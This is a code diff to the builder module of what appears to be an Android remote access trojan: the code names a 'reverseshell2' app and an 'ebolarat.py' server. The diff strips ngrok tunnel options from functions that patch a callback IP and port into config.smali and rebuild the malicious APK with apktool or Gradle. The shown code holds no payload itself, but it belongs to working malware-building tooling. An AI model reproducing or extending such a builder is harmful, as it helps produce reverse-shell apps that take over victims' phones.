@@ -482,7 +482,7 @@ def _build_with_gradle(ip, port, output, icon=None, token=None):
                 pass
 
 
-def _build_with_compiled_apk(ip, port, output, ngrok=False, ng=None, icon=None):
+def _build_with_compiled_apk(ip, port, output, icon=None):
     """Ancienne methode : patch config.smali puis rebuild via apktool (necessite Compiled_apk)."""
     editor = os.path.join(_project_root(), "Compiled_apk", "smali", "com", "example",
                           "reverseshell2", "config.smali")
@@ -534,7 +534,7 @@ def _build_with_compiled_apk(ip, port, output, ngrok=False, ng=None, icon=None):
         return False
 
 
-def build(ip, port, output, ngrok=False, ng=None, icon=None, token=None):
+def build(ip, port, output, icon=None, token=None):
     """Construit l'APK configure avec IP/port.
 
     - Si Compiled_apk/smali/.../config.smali existe : ancienne methode apktool.
@@ -544,16 +544,12 @@ def build(ip, port, output, ngrok=False, ng=None, icon=None, token=None):
     smali_config = os.path.join(_project_root(), "Compiled_apk", "smali", "com", "example",
                                 "reverseshell2", "config.smali")
     if os.path.isfile(smali_config):
-        ok = _build_with_compiled_apk(ip, port, output, ngrok=ngrok, ng=ng, icon=icon)
+        ok = _build_with_compiled_apk(ip, port, output, icon=icon)
     else:
         print(stdOutput("info") + "\033[0m\033[1mCompiled_apk absent : compilation via Android_Code/Gradle\033[0m")
         ok = _build_with_gradle(ip, port, output, icon=icon, token=token)
     if not ok:
         return False
-    if ngrok:
-        # Les tunnels ngrok sont geres par ebolarat.py (serveur multi-client),
-        # plus par l'ancien get_shell mono-client.
-        pass
     print(" ")
     return True
 
